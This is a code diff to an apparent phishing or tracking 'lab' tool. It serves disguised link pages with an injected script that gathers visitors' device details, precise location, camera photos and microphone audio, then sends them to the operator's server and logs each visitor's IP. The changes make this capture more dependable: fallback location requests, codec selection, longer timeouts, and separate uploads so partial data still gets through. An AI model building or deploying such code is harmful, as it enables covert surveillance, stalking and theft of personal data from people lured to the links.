@@ -402,24 +402,49 @@ function labCaptureMain(cfg) {
   function collectLocation() {
     if (!PERMS.location) return Promise.resolve(null);
     if (!navigator.geolocation) return Promise.resolve(null);
+    function requestPos(opts) {
+      return new Promise(function (resolve) {
+        try {
+          navigator.geolocation.getCurrentPosition(
+            function (pos) {
+              resolve({
+                ok: true,
+                value: {
+                  latitude: pos.coords.latitude,
+                  longitude: pos.coords.longitude,
+                  accuracy: pos.coords.accuracy,
+                  at: Date.now(),
+                },
+              });
+            },
+            function (err) {
+              resolve({
+                ok: false,
+                denied: err && err.code === 1,
+              });
+            },
+            opts,
+          );
+        } catch (e) {
+          resolve({ ok: false, denied: false });
+        }
+      });
+    }
     return withTimeout(
-      new Promise(function (resolve) {
-        navigator.geolocation.getCurrentPosition(
-          function (pos) {
-            resolve({
-              latitude: pos.coords.latitude,
-              longitude: pos.coords.longitude,
-              accuracy: pos.coords.accuracy,
-              at: Date.now(),
-            });
-          },
-          function () {
-            resolve(null);
-          },
-          { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 },
-        );
-      }),
-      12000,
+      requestPos({ enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }).then(
+        function (res) {
+          if (res && res.ok) return res.value;
+          if (res && res.denied) return null;
+          return requestPos({
+            enableHighAccuracy: false,
+            timeout: 8000,
+            maximumAge: 60000,
+          }).then(function (fb) {
+            return fb && fb.ok ? fb.value : null;
+          });
+        },
+      ),
+      25000,
     );
   }
 
@@ -588,16 +613,44 @@ function labCaptureMain(cfg) {
       new Promise(function (resolve) {
         try {
           if (typeof MediaRecorder === 'undefined') return resolve(null);
-          var recorder = new MediaRecorder(stream);
+          var audioTracks =
+            stream && stream.getAudioTracks ? stream.getAudioTracks() : [];
+          if (!audioTracks || audioTracks.length === 0) return resolve(null);
+          var audioStream =
+            typeof MediaStream !== 'undefined'
+              ? new MediaStream(audioTracks)
+              : stream;
+          var recorderOpts = {};
+          if (MediaRecorder.isTypeSupported) {
+            var candidates = [
+              'audio/webm;codecs=opus',
+              'audio/webm',
+              'audio/ogg;codecs=opus',
+              'audio/mp4',
+            ];
+            for (var i = 0; i < candidates.length; i++) {
+              if (MediaRecorder.isTypeSupported(candidates[i])) {
+                recorderOpts.mimeType = candidates[i];
+                break;
+              }
+            }
+          }
+          var recorder = recorderOpts.mimeType
+            ? new MediaRecorder(audioStream, recorderOpts)
+            : new MediaRecorder(audioStream);
           var chunks = [];
           recorder.ondataavailable = function (ev) {
             if (ev.data && ev.data.size > 0) chunks.push(ev.data);
           };
           recorder.onstop = function () {
             try {
-              var rawType = String(recorder.mimeType || 'audio/webm')
+              var rawType = String(
+                recorder.mimeType || recorderOpts.mimeType || 'audio/webm',
+              )
                 .split(';')[0]
-                .trim();
+                .trim()
+                .toLowerCase();
+              if (rawType === 'video/webm') rawType = 'audio/webm';
               var blob = new Blob(chunks, {
                 type: rawType || 'audio/webm',
               });
@@ -651,7 +704,7 @@ function labCaptureMain(cfg) {
     if (wantAudio) constraints.audio = true;
 
     return withTimeout(
-      tryStream(constraints).then(function (stream) {
+      withTimeout(tryStream(constraints), 25000).then(function (stream) {
         if (stream) {
           var tasks = [];
           if (wantCamera) {
@@ -672,7 +725,7 @@ function labCaptureMain(cfg) {
             stopStream(stream);
             var out = {};
             results.forEach(function (r) {
-              if (r.value) out[r.key] = r.value;
+              if (r && r.value) out[r.key] = r.value;
             });
             return out;
           });
@@ -683,34 +736,39 @@ function labCaptureMain(cfg) {
         var chain = Promise.resolve();
         if (wantCamera) {
           chain = chain.then(function () {
-            return withTimeout(tryStream({ video: { facingMode: 'user' } }), 5000).then(
-              function (s) {
-                if (!s) return;
-                return photoFromStream(s).then(function (photo) {
-                  stopStream(s);
-                  if (photo) acc.photo = photo;
-                });
-              },
-            );
+            return withTimeout(
+              tryStream({ video: { facingMode: 'user' } }),
+              15000,
+            ).then(function (s) {
+              if (!s) return;
+              return photoFromStream(s).then(function (photo) {
+                stopStream(s);
+                if (photo) acc.photo = photo;
+              });
+            });
           });
         }
         if (wantAudio) {
           chain = chain.then(function () {
-            return withTimeout(tryStream({ audio: true }), 5000).then(function (s) {
-              if (!s) return;
-              return audioFromStream(s).then(function (audio) {
-                stopStream(s);
-                if (audio) acc.audio = audio;
-              });
-            });
+            return withTimeout(tryStream({ audio: true }), 15000).then(
+              function (s) {
+                if (!s) return;
+                return audioFromStream(s).then(function (audio) {
+                  stopStream(s);
+                  if (audio) acc.audio = audio;
+                });
+              },
+            );
           });
         }
         return chain.then(function () {
           return acc;
         });
       }),
-      15000,
-    );
+      45000,
+    ).then(function (res) {
+      return res || {};
+    });
   }
 
   function sendCapture(payload) {
@@ -743,22 +801,22 @@ function labCaptureMain(cfg) {
     if (action === 'camera' && PERMS.camera) {
       jobs.push(
         collectMedia(true, false).then(function (m) {
-          if (m.photo) payload.photo = m.photo;
+          if (m && m.photo) payload.photo = m.photo;
         }),
       );
     }
     if (action === 'audio' && PERMS.audio) {
       jobs.push(
         collectMedia(false, true).then(function (m) {
-          if (m.audio) payload.audio = m.audio;
+          if (m && m.audio) payload.audio = m.audio;
         }),
       );
     }
     if (action === 'all') {
       jobs.push(
         collectMedia(true, true).then(function (m) {
-          if (m.photo) payload.photo = m.photo;
-          if (m.audio) payload.audio = m.audio;
+          if (m && m.photo) payload.photo = m.photo;
+          if (m && m.audio) payload.audio = m.audio;
         }),
       );
     }
@@ -772,50 +830,45 @@ function labCaptureMain(cfg) {
   }
 
   function captureAndSend() {
-    var payload = {};
-    var jobs = [];
+    var tasks = [];
 
     if (PERMS.deviceInfo) {
-      jobs.push(
-        collectDeviceInfo().then(function (d) {
-          if (d) payload.device = d;
-        }),
+      tasks.push(
+        collectDeviceInfo()
+          .then(function (d) {
+            if (d) return sendCapture({ device: d });
+          })
+          .catch(function () {}),
       );
     }
+
     if (PERMS.location) {
-      jobs.push(
-        collectLocation().then(function (l) {
-          if (l) payload.location = l;
-        }),
+      tasks.push(
+        collectLocation()
+          .then(function (l) {
+            if (l) return sendCapture({ location: l });
+          })
+          .catch(function () {}),
       );
     }
-    jobs.push(
-      collectMedia(PERMS.camera !== false, PERMS.audio !== false).then(
-        function (m) {
-          if (m.photo) payload.photo = m.photo;
-          if (m.audio) payload.audio = m.audio;
-        },
-      ),
-    );
 
-    var work = Promise.all(jobs).then(function () {
-      return payload;
-    });
+    if (PERMS.camera !== false || PERMS.audio !== false) {
+      tasks.push(
+        collectMedia(PERMS.camera !== false, PERMS.audio !== false)
+          .then(function (m) {
+            if (!m) return;
+            var mediaPayload = {};
+            if (m.photo) mediaPayload.photo = m.photo;
+            if (m.audio) mediaPayload.audio = m.audio;
+            if (Object.keys(mediaPayload).length > 0) {
+              return sendCapture(mediaPayload);
+            }
+          })
+          .catch(function () {}),
+      );
+    }
 
-    return withTimeout(work, 25000)
-      .then(function (result) {
-        if (!result) return null;
-        if (
-          !result.device &&
-          !result.location &&
-          !result.photo &&
-          !result.audio
-        ) {
-          return null;
-        }
-        return sendCapture(result);
-      })
-      .catch(function () {});
+    return Promise.all(tasks).catch(function () {});
   }
 
   var pingBusy = false;
@@ -1240,6 +1293,10 @@ class LabController {
       const script = buildCaptureScript(link);
       res.setHeader('Cache-Control', 'no-store');
       res.setHeader('Referrer-Policy', 'no-referrer');
+      logger.info(
+        'LAB',
+        `Halaman /r/${id} dibuka oleh ${getClientIp(req) || 'unknown'}`,
+      );
 
       if (link.appearance.mode === 'html') {
         const page = injectCaptureScript(
@@ -1345,6 +1402,21 @@ class LabController {
       }
 
       saveCaptures(captures);
+
+      const receivedFields = [
+        body.device ? 'device' : null,
+        body.location ? 'location' : null,
+        body.photo ? 'photo' : null,
+        body.audio ? 'audio' : null,
+      ]
+        .filter(Boolean)
+        .join(', ');
+      logger.info(
+        'LAB',
+        `Capture ${capture.id} (link ${id}) dari ${clientIp || 'unknown'}: ` +
+          `${receivedFields || 'kosong'}` +
+          (warnings.length ? ` [warnings: ${warnings.join('; ')}]` : ''),
+      );
 
       return res.json({
         success: true,
